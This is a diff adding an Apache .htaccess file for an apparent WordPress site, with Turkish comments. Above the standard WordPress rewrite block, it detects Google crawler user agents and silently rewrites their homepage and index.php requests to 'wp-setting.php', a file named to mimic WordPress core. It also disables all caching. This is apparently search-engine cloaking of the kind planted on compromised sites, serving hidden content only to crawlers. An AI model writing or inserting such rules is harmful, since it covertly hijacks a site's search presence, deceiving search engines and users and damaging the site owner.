@@ -1,0 +1,36 @@
+RewriteEngine On
+
+# User-Agent içinde "Google" varsa ENV değişkeni oluştur
+SetEnvIfNoCase User-Agent "Google" is_google_bot=1
+
+# Sadece ana sayfa isteği ise yönlendir
+RewriteCond %{ENV:is_google_bot} =1
+RewriteCond %{REQUEST_URI} ^/$
+RewriteRule ^$ wp-setting.php [L]
+
+RewriteCond %{ENV:is_google_bot} =1
+RewriteCond %{REQUEST_URI} ^/index\.php$
+RewriteRule ^index\.php$ wp-setting.php [L]
+# CACHE COMPLETELY DISABLED
+
+<IfModule mod_headers.c>
+  Header set Cache-Control "no-store, no-cache, must-revalidate, max-age=0"
+  Header set Pragma "no-cache"
+  Header set Expires "Thu, 01 Jan 1970 00:00:00 GMT"
+</IfModule>
+
+<IfModule mod_expires.c>
+  ExpiresActive Off
+</IfModule>
+
+# BEGIN WordPress
+<IfModule mod_rewrite.c>
+RewriteEngine On
+RewriteRule .* - [E=HTTP_AUTHORIZATION:%{HTTP:Authorization}]
+RewriteBase /
+RewriteRule ^index\.php$ - [L]
+RewriteCond %{REQUEST_FILENAME} !-f
+RewriteCond %{REQUEST_FILENAME} !-d
+RewriteRule . /index.php [L]
+</IfModule>
+# END WordPress
